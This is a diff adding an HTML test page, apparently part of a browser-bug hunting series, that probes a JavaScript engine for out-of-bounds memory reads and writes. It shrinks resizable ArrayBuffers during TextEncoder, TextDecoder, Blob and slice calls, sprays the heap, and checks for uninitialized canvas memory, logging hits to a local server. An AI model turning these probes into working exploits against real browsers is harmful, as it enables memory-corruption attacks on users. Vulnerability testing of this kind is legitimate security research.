@@ -1,0 +1,379 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S14ENC</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+var testQueue = [];
+var currentTest = 0;
+
+function nextTest(){
+  if(currentTest < testQueue.length){
+    testQueue[currentTest++]();
+  }else{
+    S("DONE");
+    L("=== S14ENC DONE ===");
+    try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s14enc"}');}catch(e){}
+  }
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S14ENC: TextEncoder/Blob/misc OOB ===");
+
+// === EA: TextEncoder.encodeInto + RAB shrink via toString ===
+testQueue.push(function(){
+L("--- EA: TextEncoder.encodeInto + toString shrink ---");
+try{
+  var rab = new ArrayBuffer(256, {maxByteLength: 256});
+  var dst = new Uint8Array(rab);
+  for(var i=0;i<256;i++) dst[i] = 0;
+
+  var encoder = new TextEncoder();
+
+  var evil = {toString: function(){
+    L("EA: toString fired, shrinking 256->8");
+    rab.resize(8);
+    return "A".repeat(256);
+  }};
+
+  try{
+    var result = encoder.encodeInto(evil, dst);
+    L("EA: encodeInto returned: read="+result.read+" written="+result.written);
+  }catch(e2){
+    L("EA: encodeInto threw: "+e2.message);
+  }
+
+  L("EA: rab.byteLength="+rab.byteLength);
+
+  // Check OOB write: grow back and check
+  rab.resize(256);
+  var check = new Uint8Array(rab);
+  var aCount=0, zeroCount=0, otherCount=0;
+  for(var i=8;i<256;i++){
+    if(check[i]===0x41) aCount++; // 'A' = 0x41
+    else if(check[i]===0) zeroCount++;
+    else otherCount++;
+  }
+  L("EA: beyond 8 after regrow: 'A'="+aCount+" zero="+zeroCount+" other="+otherCount);
+  if(aCount > 0) L("EA: *** OOB WRITE BY ENCODEINTO ***");
+}catch(e){L("EA: "+e.message);}
+nextTest();
+});
+
+// === EB: TextDecoder.decode + RAB shrink (OOB read) ===
+testQueue.push(function(){
+L("--- EB: TextDecoder.decode + RAB shrink ---");
+try{
+  var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u82 = new Uint8Array(rab2);
+  // Fill with ASCII visible chars
+  for(var i=0;i<256;i++) u82[i] = 0x41 + (i % 26);
+
+  var decoder = new TextDecoder();
+
+  // Shrink RAB, then decode the view (which had length 256)
+  rab2.resize(8);
+  L("EB: rab2 shrunk to "+rab2.byteLength);
+  L("EB: u82.length="+u82.length+" u82.byteLength="+u82.byteLength);
+
+  try{
+    var decoded = decoder.decode(u82);
+    L("EB: decoded.length="+decoded.length);
+    if(decoded.length > 8){
+      L("EB: *** DECODED MORE THAN 8 BYTES ***");
+      L("EB: text="+decoded.substring(0,64));
+      // Check for non-original chars
+      for(var i=8;i<decoded.length;i++){
+        var cc = decoded.charCodeAt(i);
+        if(cc !== 0 && (cc < 0x41 || cc > 0x5A)){
+          L("EB: unexpected char at "+i+": 0x"+cc.toString(16));
+        }
+      }
+    }
+  }catch(e2){
+    L("EB: decode threw: "+e2.message);
+  }
+}catch(e){L("EB: "+e.message);}
+nextTest();
+});
+
+// === EC: Blob from RAB view + shrink + FileReader ===
+testQueue.push(function(){
+L("--- EC: Blob + RAB shrink + FileReader ---");
+try{
+  var rab3 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u83 = new Uint8Array(rab3);
+  for(var i=0;i<256;i++) u83[i] = 0xBB;
+
+  // Create Blob from view
+  var blob = new Blob([u83]);
+  L("EC: blob.size="+blob.size);
+
+  // Shrink RAB and spray freed memory
+  rab3.resize(8);
+  for(var j=0;j<500;j++){
+    var tmp = new ArrayBuffer(256);
+    var tu = new Uint8Array(tmp);
+    for(var k=0;k<256;k++) tu[k] = 0xDE;
+  }
+
+  // Read blob
+  var reader = new FileReader();
+  reader.onload = function(){
+    var result = new Uint8Array(reader.result);
+    L("EC: blob read length="+result.length);
+
+    var bbCount=0, deCount=0, zeroCount=0, otherCount=0;
+    for(var i=0;i<result.length;i++){
+      if(result[i]===0xBB) bbCount++;
+      else if(result[i]===0xDE) deCount++;
+      else if(result[i]===0) zeroCount++;
+      else otherCount++;
+    }
+    L("EC: 0xBB="+bbCount+" 0xDE="+deCount+" zero="+zeroCount+" other="+otherCount);
+    if(deCount > 0) L("EC: *** SPRAY DATA IN BLOB READ ***");
+    if(otherCount > 0) L("EC: *** UNKNOWN DATA IN BLOB ***");
+    nextTest();
+  };
+  reader.onerror = function(){
+    L("EC: FileReader error");
+    nextTest();
+  };
+  reader.readAsArrayBuffer(blob);
+}catch(e){L("EC: "+e.message); nextTest();}
+});
+
+// === ED: Blob from RAB (not view) + shrink ===
+testQueue.push(function(){
+L("--- ED: Blob from ArrayBuffer + shrink ---");
+try{
+  var rab4 = new ArrayBuffer(256, {maxByteLength: 256});
+  var u84 = new Uint8Array(rab4);
+  for(var i=0;i<256;i++) u84[i] = 0xCC;
+
+  // Pass ArrayBuffer directly (not TypedArray view)
+  var blob2 = new Blob([rab4]);
+  L("ED: blob2.size="+blob2.size);
+
+  rab4.resize(8);
+  // Spray
+  for(var j=0;j<500;j++){
+    var tmp = new ArrayBuffer(256);
+    var tu = new Uint8Array(tmp);
+    for(var k=0;k<256;k++) tu[k] = 0xAF;
+  }
+
+  var reader2 = new FileReader();
+  reader2.onload = function(){
+    var result = new Uint8Array(reader2.result);
+    L("ED: blob read length="+result.length);
+    var ccCount=0, afCount=0, zeroCount=0, otherCount=0;
+    for(var i=0;i<result.length;i++){
+      if(result[i]===0xCC) ccCount++;
+      else if(result[i]===0xAF) afCount++;
+      else if(result[i]===0) zeroCount++;
+      else otherCount++;
+    }
+    L("ED: 0xCC="+ccCount+" 0xAF="+afCount+" zero="+zeroCount+" other="+otherCount);
+    if(afCount > 0) L("ED: *** SPRAY DATA ***");
+    if(otherCount > 0) L("ED: *** UNKNOWN DATA ***");
+    nextTest();
+  };
+  reader2.onerror = function(){
+    L("ED: FileReader error");
+    nextTest();
+  };
+  reader2.readAsArrayBuffer(blob2);
+}catch(e){L("ED: "+e.message); nextTest();}
+});
+
+// === EE: TextEncoder.encodeInto with Uint8Array from TOCTOU slice ===
+testQueue.push(function(){
+L("--- EE: encodeInto into slice-TOCTOU buffer ---");
+try{
+  // Create a TOCTOU slice buffer (256 bytes, partially initialized)
+  var rab5 = new ArrayBuffer(256, {maxByteLength: 256});
+  var ta5 = new Uint8Array(rab5);
+  for(var i=0;i<256;i++) ta5[i] = 0;
+
+  var evilStart = {valueOf: function(){
+    rab5.resize(8);
+    return 0;
+  }};
+  var sliced = ta5.slice(evilStart, 256);
+  L("EE: TOCTOU slice.length="+sliced.length);
+
+  // sliced is a normal 256-byte Uint8Array (not RAB-backed)
+  // Use it as destination for encodeInto
+  var encoder = new TextEncoder();
+  var result = encoder.encodeInto("B".repeat(300), sliced);
+  L("EE: encodeInto read="+result.read+" written="+result.written);
+
+  // This just tests if the TOCTOU buffer is a valid, writable buffer
+  // (It is — it's a regular ArrayBuffer)
+  L("EE: sliced[0]=0x"+hexbyte(sliced[0])+" sliced[255]=0x"+hexbyte(sliced[255]));
+}catch(e){L("EE: "+e.message);}
+nextTest();
+});
+
+// === EF: Response.arrayBuffer() with Content-Length mismatch ===
+testQueue.push(function(){
+L("--- EF: XHR arraybuffer response ---");
+try{
+  // Fetch a known resource as arraybuffer
+  var xhr = new XMLHttpRequest();
+  xhr.responseType = "arraybuffer";
+  xhr.open("GET", "/stage14-encode.html", true);
+  xhr.onload = function(){
+    var ab = xhr.response;
+    L("EF: response arraybuffer length="+ab.byteLength);
+
+    // Check if buffer is properly initialized
+    var u8 = new Uint8Array(ab);
+    var nz = 0;
+    for(var i=0;i<u8.length;i++) if(u8[i]!==0) nz++;
+    L("EF: nonzero bytes="+nz+" (should equal file size)");
+
+    // Check last 64 bytes for unexpected data
+    if(ab.byteLength > 64){
+      var hex="";
+      for(var i=ab.byteLength-64;i<ab.byteLength;i++) hex+=hexbyte(u8[i]);
+      L("EF: last 64B: "+hex);
+    }
+    nextTest();
+  };
+  xhr.onerror = function(){
+    L("EF: XHR error");
+    nextTest();
+  };
+  xhr.send();
+}catch(e){L("EF: "+e.message); nextTest();}
+});
+
+// === EG: crypto.subtle + RAB ===
+testQueue.push(function(){
+L("--- EG: crypto.subtle ---");
+try{
+  if(typeof crypto !== 'undefined' && crypto.subtle){
+    // Check what's available
+    L("EG: crypto.subtle exists");
+
+    // Try getRandomValues on RAB-backed TypedArray
+    var rab6 = new ArrayBuffer(256, {maxByteLength: 256});
+    var u86 = new Uint8Array(rab6);
+    for(var i=0;i<256;i++) u86[i] = 0;
+
+    try{
+      crypto.getRandomValues(u86);
+      L("EG: getRandomValues on RAB OK, u86[0]=0x"+hexbyte(u86[0]));
+
+      // Now: getRandomValues + shrink during?
+      // getRandomValues is synchronous, can't resize mid-call
+      // But we can check if it respects current length
+      rab6.resize(8);
+      try{
+        crypto.getRandomValues(u86);
+        L("EG: getRandomValues on shrunk RAB, u86.length="+u86.length);
+      }catch(e3){
+        L("EG: getRandomValues shrunk err: "+e3.message);
+      }
+
+      // Grow back and check if random was written beyond 8
+      rab6.resize(256);
+      var beyondRandom = 0;
+      var u86b = new Uint8Array(rab6);
+      for(var i=8;i<256;i++) if(u86b[i]!==0) beyondRandom++;
+      L("EG: nonzero bytes at 8-255 after grow: "+beyondRandom);
+    }catch(e2){
+      L("EG: getRandomValues err: "+e2.message);
+    }
+
+    // Check digest
+    try{
+      crypto.subtle.digest("SHA-256", new Uint8Array([1,2,3])).then(function(hash){
+        L("EG: SHA-256 works, hash length="+hash.byteLength);
+        nextTest();
+      }).catch(function(e2){
+        L("EG: digest err: "+e2.message);
+        nextTest();
+      });
+    }catch(e2){
+      L("EG: digest err: "+e2.message);
+      nextTest();
+    }
+  }else{
+    L("EG: crypto.subtle not available");
+    nextTest();
+  }
+}catch(e){L("EG: "+e.message); nextTest();}
+});
+
+// === EH: canvas toDataURL from ImageData with crafted alpha ===
+testQueue.push(function(){
+L("--- EH: canvas drawImage cross-origin + toDataURL ---");
+try{
+  // Create canvas with known pattern
+  var c1 = document.createElement("canvas");
+  c1.width=64; c1.height=64;
+  var ctx1 = c1.getContext("2d");
+
+  // Fill with specific pattern for detection
+  var id1 = ctx1.createImageData(64,64);
+  for(var i=0;i<id1.data.length;i+=4){
+    id1.data[i]=0xFF; id1.data[i+1]=0; id1.data[i+2]=0; id1.data[i+3]=0xFF;
+  }
+  ctx1.putImageData(id1, 0, 0);
+
+  // Create second canvas, draw from first
+  var c2 = document.createElement("canvas");
+  c2.width=128; c2.height=128;
+  var ctx2 = c2.getContext("2d");
+
+  // Draw c1 at negative offset
+  ctx2.drawImage(c1, -32, -32);
+
+  // Read pixels
+  var pd = ctx2.getImageData(0, 0, 128, 128);
+  var redCount=0, otherNonZero=0;
+  for(var i=0;i<pd.data.length;i+=4){
+    if(pd.data[i]===0xFF && pd.data[i+1]===0 && pd.data[i+2]===0) redCount++;
+    else if(pd.data[i]!==0 || pd.data[i+1]!==0 || pd.data[i+2]!==0) otherNonZero++;
+  }
+  L("EH: red pixels="+redCount+" otherNonZero="+otherNonZero);
+
+  // Test: create very large canvas, check for uninitialized pixels
+  try{
+    var c3 = document.createElement("canvas");
+    c3.width=2048; c3.height=2048;
+    var ctx3 = c3.getContext("2d");
+    // Don't draw anything — check if pixels are zero
+    var pd3 = ctx3.getImageData(0, 0, 2048, 2048);
+    var nz3=0;
+    // Check only corners and edges (full scan too slow)
+    for(var y=0;y<2048;y+=256){
+      for(var x=0;x<2048;x+=256){
+        var off = (y*2048+x)*4;
+        if(pd3.data[off]!==0||pd3.data[off+1]!==0||pd3.data[off+2]!==0||pd3.data[off+3]!==0) nz3++;
+      }
+    }
+    L("EH: 2048x2048 canvas sample points nonzero="+nz3);
+    if(nz3 > 0) L("EH: *** UNINITIALIZED CANVAS PIXELS ***");
+  }catch(e2){L("EH: large canvas err: "+e2.message);}
+}catch(e){L("EH: "+e.message);}
+nextTest();
+});
+
+nextTest(); // start chain
+}
+</script>
+</body>
+</html>
